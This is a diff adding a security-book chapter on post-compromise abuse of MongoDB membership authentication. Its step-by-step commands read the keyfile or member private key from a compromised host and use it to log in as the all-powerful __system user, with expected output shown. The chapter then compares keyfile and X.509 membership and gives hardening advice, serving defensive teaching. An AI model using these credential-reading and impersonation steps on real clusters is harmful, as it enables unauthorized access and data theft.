@@ -1,0 +1,158 @@
+# Post-Compromise: Abusing MongoDB Membership Authentication {#sec-ch17}
+
+::: {.callout-note title="Builds On"}
+This advanced topic integrates **Chapter 3** (@sec-ch03), in particular the internal PKI in @sec-ch03-pki and encryption at rest in @sec-ch03-ear, and **Chapter 4** (@sec-ch04), in particular X.509 authentication in @sec-ch04-x509. Those chapters built the keyfile and the member certificates. This chapter shows, step by step, what an attacker who already holds a privileged account on the *host* can do with them — and why that shapes how you protect them.
+:::
+
+::: {.callout-important title="Scope and Intent"}
+Everything below assumes the attacker has **already won the host**: they hold `root` or the `mongodb` service account on a cluster node, the starting point quantified in @sec-ch16. The purpose is defensive. Understanding precisely how a stolen keyfile or member key is replayed is the only way to understand why the hardening in @sec-ch17-hardening and @sec-ch21 is necessary. This is the attacker's view of controls Woodgrove has already deployed on its own systems.
+:::
+
+## Threat Model: Root on the Host {#sec-ch17-model}
+
+Replica-set and sharded-cluster members must authenticate *to each other* before they will replicate data. This is **membership authentication** (also called internal or cluster authentication), and it is separate from the user authentication of @sec-ch04. MongoDB offers two mechanisms, set by `security.clusterAuthMode`:
+
+- **`keyFile`** — every member shares one secret: the contents of a keyfile.
+- **`x509`** — every member presents a TLS certificate whose subject matches an agreed pattern.
+
+The member identity, however it is proven, maps to the built-in `__system` user, which holds the `__system` role. That role is **not** an ordinary admin role: it bypasses the RBAC of @sec-ch05 and can act on any database. An attacker who can authenticate as a member therefore obtains the single most powerful identity in the cluster — and does so *without touching the user credentials* OIDC and X.509 were set up to protect.
+
+The question this chapter answers is: given a foothold on the host, how much work is it to get there, and which of the two mechanisms makes that work harder?
+
+## Step-by-Step: Abusing the Keyfile {#sec-ch17-keyfile}
+
+> **Scope:** Attacker shell on a cluster node, running as `root` or `mongodb`. Read-only reconnaissance followed by a single authenticated connection.
+>
+> **Gap exposed:** A keyfile is a *static shared password* that is identical on every node and, by default, never expires. One readable copy is cluster-wide, permanent `__system` access.
+
+**Step 1 — Locate the running configuration.** The attacker reads the process arguments and the config file to learn the auth mode and the keyfile path.
+
+```bash
+# Which auth mode, and where is the secret?
+ps -o args= -C mongod
+grep -E 'clusterAuthMode|keyFile|bindIp|tls' /etc/mongod.conf
+```
+
+Expected output:
+
+```text
+/usr/bin/mongod --config /etc/mongod.conf
+  clusterAuthMode: keyFile
+  keyFile: /etc/mongodb/keyfile
+  # net.tls.mode: requireTLS
+```
+
+**Step 2 — Read the shared secret.** The keyfile is a base64 string. MongoDB strips whitespace before using it, so the *password* is the file content with spaces and newlines removed.
+
+```bash
+# The keyfile IS the password for the __system user.
+cat /etc/mongodb/keyfile
+# Normalize exactly as mongod does (strip all whitespace):
+tr -d '[:space:]' < /etc/mongodb/keyfile
+```
+
+Expected output:
+
+```text
+k3yF1leBase64Secret...AbCdEf==
+k3yF1leBase64Secret...AbCdEf==
+```
+
+**Step 3 — Authenticate as `__system`.** The `__system` user lives in the `local` database and authenticates with SCRAM, using the normalized keyfile as its password.
+
+```bash
+mongosh --tls --tlsCAFile /etc/mongodb/woodgrove-ca.crt \
+  --authenticationDatabase local \
+  --authenticationMechanism SCRAM-SHA-256 \
+  -u __system -p "$(tr -d '[:space:]' < /etc/mongodb/keyfile)"
+```
+
+Expected output:
+
+```text
+Current Mongosh Log ID: ...
+Connecting to: mongodb://<credentials>@127.0.0.1:27017/?...
+rs0 [direct: primary] test>
+```
+
+The attacker is now `__system`. RBAC is irrelevant: they can `db.getSiblingDB('woodgrove_insurance')` and read every collection, or add a rogue member to the replica set to stream the entire dataset off-box under cover of normal replication. The encryption at rest of @sec-ch03-ear does **not** help here — the server decrypts WiredTiger pages transparently for any authenticated reader.
+
+## Step-by-Step: Abusing the X.509 Member Certificate {#sec-ch17-x509}
+
+> **Scope:** Attacker shell on a cluster node with `clusterAuthMode: x509`. Reads the member PEM, then connects as a cluster member.
+>
+> **Gap exposed:** Membership is proven by possession of the member *private key*. If the attacker can read that key file, they can impersonate a member — but, unlike the keyfile, the key is per-host, has an expiry, and can be revoked.
+
+**Step 1 — Locate the member certificate and key.** With X.509 membership, `net.tls.clusterFile` (or `certificateKeyFile`) points at the member PEM.
+
+```bash
+grep -E 'clusterAuthMode|clusterFile|certificateKeyFile|CAFile' /etc/mongod.conf
+```
+
+Expected output:
+
+```text
+  clusterAuthMode: x509
+  net.tls.clusterFile: /etc/mongodb/member.pem
+  net.tls.certificateKeyFile: /etc/mongodb/member.pem
+  net.tls.CAFile: /etc/mongodb/woodgrove-ca.crt
+```
+
+**Step 2 — Inspect the subject that proves membership.** A certificate counts as a member when its subject's `O`, `OU` and `DC` attributes match the other members' (the server compares them against its own certificate by default).
+
+```bash
+openssl x509 -in /etc/mongodb/member.pem -noout -subject -enddate
+```
+
+Expected output:
+
+```text
+subject=C=US, ST=FL, L=Miami, O=Woodgrove Insurance, OU=Cluster, CN=mongodb-member
+notAfter=Jun  1 00:00:00 2027 GMT
+```
+
+**Step 3 — Authenticate as a member.** Presenting the stolen member key over TLS is sufficient; MongoDB derives `__system` from the matching subject attributes.
+
+```bash
+mongosh --tls --tlsCAFile /etc/mongodb/woodgrove-ca.crt \
+  --tlsCertificateKeyFile /etc/mongodb/member.pem \
+  --authenticationDatabase '$external' \
+  --authenticationMechanism MONGODB-X509
+```
+
+Expected output:
+
+```text
+rs0 [direct: primary] test>
+```
+
+The outcome is the same `__system` access as the keyfile path. The difference is entirely in what the defender can do *about* the stolen secret afterwards — which is the whole point of the comparison below.
+
+## Keyfile vs X.509: Pros and Cons {#sec-ch17-compare}
+
+| Property | Keyfile | X.509 member certificate |
+| :--- | :--- | :--- |
+| Secret shape | One static base64 string | Per-host key + certificate |
+| Same secret on every node? | **Yes** — one leak is cluster-wide | No — each node can have its own key |
+| Expiry | **None** by default | Built in (`notAfter`) — caps the replay window |
+| Revocation | None — must regenerate and roll the whole cluster | **CRL / OCSP** revokes a single node's cert |
+| Rotation | Painful: rolling restart with both old and new secrets | Reissue one certificate from the CA (@sec-ch03-pki) |
+| Operational cost | Low (just a file) | Higher (needs a PKI and its lifecycle) |
+| Ties into user auth | No | Yes — same PKI as @sec-ch04-x509 |
+| Granular trust | All-or-nothing | Can pin exact subject/extension (see below) |
+
+**Verdict for Woodgrove.** X.509 membership is the stronger choice and the one consistent with the PKI already built in @sec-ch03-pki. A keyfile's fatal weakness is not that it can be stolen — so can a private key — but that it is *static, shared and unrevocable*: the same secret sits on every node, never expires, and the only response to a leak is a cluster-wide regeneration. An X.509 member key is per-host, expires on a known date, and can be revoked in minutes through the CRL or OCSP without touching the other nodes.
+
+## Further Hardening {#sec-ch17-hardening}
+
+Neither mechanism stops an attacker who is already `root` from reading the secret. The defensive goal is therefore layered: make the secret harder to read, make a stolen secret less useful, and make its use loud.
+
+- **Separate the member CA from the client CA.** Use `net.tls.clusterCAFile` so that member certificates chain to a *different* CA than ordinary client certificates. A stolen KYC-microservice client certificate (@sec-ch04-x509) then cannot be replayed as a cluster member, even though both are X.509.
+- **Pin the membership identity precisely.** On MongoDB Enterprise 7.0+ (and 9.0, the target of this book — see @sec-ch01-platform) restrict which certificates count as members with `tlsClusterAuthX509.attributes` or `tlsClusterAuthX509.extensionValue`, instead of relying on the default "same O/OU/DC" comparison. This narrows membership to one exact subject or a custom extension OID.
+- **Lock down the files at the host level.** The member PEM and keyfile must be `0400`, owned by the `mongodb` service account, on a mount an ordinary compromise of another service cannot reach. This is exactly the ownership and sandboxing work of @sec-ch21 — the single most effective barrier against Step 2 of both attacks above.
+- **Audit `__system` authentication.** A successful `authenticate` as `__system` from an unexpected host, or a `replSetReconfig` adding an unknown member, is one of the highest-value signals in the book. Route it through the targeted audit filter of @sec-ch13 to the WORM store of @sec-ch13-worm, and alert on it via @sec-ch14.
+- **Prefer short-lived member certificates.** The shorter the `notAfter` window, the smaller the value of a stolen key. An automated issuance pipeline from the internal CA makes weekly rotation practical.
+
+::: {.callout-note title="MongoDB Atlas Equivalent"}
+Atlas manages membership authentication internally; customers never see a keyfile or a member certificate, and inter-node authentication is handled by the platform. The equivalent customer-side control is to restrict who can reach the cluster at all (network peering, private endpoints and IP access lists) and to use database-level X.509 or OIDC for application identities. The lesson of this chapter — that host access defeats database cryptography — is one of the strongest arguments for a managed control plane where customers have no host to lose.
+:::
